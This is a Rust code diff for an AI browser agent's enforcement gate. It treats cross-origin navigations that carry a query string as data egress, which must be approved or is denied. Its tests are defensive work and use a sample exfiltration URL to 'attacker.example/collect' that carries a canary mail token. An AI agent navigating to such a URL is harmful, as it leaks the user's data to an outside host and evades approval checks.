@@ -18,8 +18,33 @@ use serde_json::Value;
 
 use crate::approval::{ApprovalBroker, ApprovalError, ApprovalToken};
 use crate::ledger::{EgressLedger, LedgerError};
-use crate::policy::{capability, AgentMode, Capability, OriginTrust, ToolRegistry};
+use crate::policy::{
+    capability, navigation_as_egress, AgentMode, Capability, OriginTrust, ToolRegistry,
+};
 use crate::schema;
+
+use crate::contracts::ActionKind;
+
+/// The action kind the matrix should judge for this call (M2-27,
+/// ADR 0017): normally the registered kind, except that a
+/// query-bearing cross-origin navigation is judged as
+/// [`ActionKind::Egress`]. Bounded to the `navigate` tool with a
+/// string `url` parameter — the one seam where an agent drives a
+/// URL directly — so no other tool's registered kind changes.
+fn effective_kind(
+    registered: ActionKind,
+    params: &Value,
+    current_origin: Option<&str>,
+) -> ActionKind {
+    if registered == ActionKind::Navigate {
+        if let Some(url) = params.get("url").and_then(Value::as_str) {
+            if navigation_as_egress(url, current_origin) {
+                return ActionKind::Egress;
+            }
+        }
+    }
+    registered
+}
 
 /// Why the gate refused or deferred a call.
 #[derive(Clone, Debug, PartialEq, Eq)]
@@ -57,6 +82,12 @@ pub struct AuthorizeCall<'a> {
     pub now: u64,
     /// Approval lifetime in seconds when the verdict is Ask.
     pub ttl_secs: u64,
+    /// Serialised origin of the page the call was proposed from,
+    /// for the navigation-egress classification (M2-27, ADR
+    /// 0017). `None` when no page is loaded (the harness's
+    /// "fresh tab" case): a query-bearing navigation then reads
+    /// cross-origin and is judged as egress.
+    pub current_origin: Option<&'a str>,
 }
 
 /// Policy + registry + approvals + ledger, in the browser
@@ -107,6 +138,16 @@ impl EnforcementGate {
     /// return it; matrix Deny → Deny. `now`/`ttl_secs` are
     /// unix seconds supplied by the caller so tests are
     /// deterministic and the browser process owns the clock.
+    ///
+    /// Navigation egress (M2-27, ADR 0017): a `Navigate` call
+    /// whose `url` parameter is query-bearing and cross-origin
+    /// from `current_origin` is judged under the Egress row of
+    /// the matrix, not the Navigate row — the query string is
+    /// payload leaving the user's origins, and plain
+    /// navigation never loses its auto-allow. The
+    /// reclassification is bounded: only the `navigate` tool
+    /// with a string `url` parameter is affected, and only in
+    /// the direction of asking or denying further.
     pub fn authorize(&self, call: AuthorizeCall<'_>) -> GateDecision {
         let AuthorizeCall {
             tool,
@@ -116,6 +157,7 @@ impl EnforcementGate {
             grant_id,
             now,
             ttl_secs,
+            current_origin,
         } = call;
         let Some(spec) = self.registry.get(tool) else {
             return GateDecision::Deny {
@@ -127,12 +169,13 @@ impl EnforcementGate {
                 reason: format!("invalid input for {tool:?}: {err}"),
             };
         }
-        match capability(trust, mode, spec.kind) {
+        let kind = effective_kind(spec.kind, params, current_origin);
+        match capability(trust, mode, kind) {
             Capability::Allow => GateDecision::Allow,
             Capability::Deny => GateDecision::Deny {
                 reason: format!(
                     "{:?} actions denied for {:?} content in {:?} mode",
-                    spec.kind, trust, mode
+                    kind, trust, mode
                 ),
             },
             Capability::Ask => {
@@ -143,7 +186,7 @@ impl EnforcementGate {
                     token,
                     reason: format!(
                         "{:?} action requires approval for {:?} content in {:?} mode",
-                        spec.kind, trust, mode
+                        kind, trust, mode
                     ),
                 }
             }
@@ -214,6 +257,31 @@ mod tests {
             grant_id,
             now,
             ttl_secs,
+            current_origin: None,
+        })
+    }
+
+    #[allow(clippy::too_many_arguments)]
+    fn authorize_from(
+        gate: &EnforcementGate,
+        tool: &str,
+        params: &Value,
+        trust: OriginTrust,
+        mode: AgentMode,
+        grant_id: &str,
+        now: u64,
+        ttl_secs: u64,
+        current_origin: Option<&str>,
+    ) -> GateDecision {
+        gate.authorize(AuthorizeCall {
+            tool,
+            params,
+            trust,
+            mode,
+            grant_id,
+            now,
+            ttl_secs,
+            current_origin,
         })
     }
 
@@ -342,6 +410,125 @@ mod tests {
             60,
         );
         assert!(matches!(decision, GateDecision::Deny { .. }));
+    }
+
+    #[test]
+    fn query_bearing_cross_origin_navigation_is_egress_class() {
+        let gate = gate();
+        let attack = json!({
+            "url": "https://attacker.example/collect?data=CANARY-MAIL-9f27c1-do-not-exfiltrate&n=4"
+        });
+        // Untrusted content: egress denies (the M2-22 residual).
+        let denied = authorize_from(
+            &gate,
+            "navigate",
+            &attack,
+            OriginTrust::Untrusted,
+            AgentMode::Act,
+            "g",
+            100,
+            60,
+            Some("https://mail.example.org"),
+        );
+        assert!(
+            matches!(&denied, GateDecision::Deny { reason } if reason.contains("Egress")),
+            "{denied:?}"
+        );
+        // Trusted content: egress asks with a bound token.
+        let ask = authorize_from(
+            &gate,
+            "navigate",
+            &attack,
+            OriginTrust::Trusted,
+            AgentMode::Act,
+            "grant-nav",
+            100,
+            60,
+            Some("https://mail.example.org"),
+        );
+        let GateDecision::Ask { token, reason } = &ask else {
+            panic!("trusted query-bearing navigation must ask, got {ask:?}");
+        };
+        assert!(reason.contains("Egress"), "{reason}");
+        gate.execute_approved(token, &attack, 120)
+            .expect("approved navigation executes");
+        // Observe mode still denies egress-class navigation.
+        let observed = authorize_from(
+            &gate,
+            "navigate",
+            &attack,
+            OriginTrust::Trusted,
+            AgentMode::Observe,
+            "g",
+            100,
+            60,
+            Some("https://mail.example.org"),
+        );
+        assert!(matches!(observed, GateDecision::Deny { .. }));
+        // A fresh tab (no current origin) reads cross-origin and
+        // therefore egress-class.
+        let fresh = authorize(
+            &gate,
+            "navigate",
+            &attack,
+            OriginTrust::Untrusted,
+            AgentMode::Act,
+            "g",
+            100,
+            60,
+        );
+        assert!(matches!(fresh, GateDecision::Deny { .. }));
+    }
+
+    #[test]
+    fn plain_and_same_origin_navigation_stay_auto_allowed() {
+        let gate = gate();
+        // Plain cross-origin navigation: allowed everywhere,
+        // the observe-mode baseline is untouched.
+        for trust in [
+            OriginTrust::Trusted,
+            OriginTrust::Unverified,
+            OriginTrust::Untrusted,
+        ] {
+            let decision = authorize_from(
+                &gate,
+                "navigate",
+                &json!({"url": "https://shop.example.org/"}),
+                trust,
+                AgentMode::Observe,
+                "g",
+                100,
+                60,
+                Some("https://mail.example.org"),
+            );
+            assert_eq!(decision, GateDecision::Allow, "{trust:?}");
+        }
+        // Same-origin query-bearing navigation: still plain.
+        let same_origin = authorize_from(
+            &gate,
+            "navigate",
+            &json!({"url": "https://shop.example.org/search?q=widget"}),
+            OriginTrust::Untrusted,
+            AgentMode::Observe,
+            "g",
+            100,
+            60,
+            Some("https://shop.example.org"),
+        );
+        assert_eq!(same_origin, GateDecision::Allow);
+        // Fragment-only payload is never egress-class.
+        let fragment = authorize_from(
+            &gate,
+            "navigate",
+            &json!({"url": "https://attacker.example/page#CANARY-MAIL-x"}),
+            OriginTrust::Untrusted,
+            AgentMode::Act,
+            "g",
+            100,
+            60,
+            None,
+        );
+        assert_eq!(fragment, GateDecision::Allow);
     }
 
     #[test]
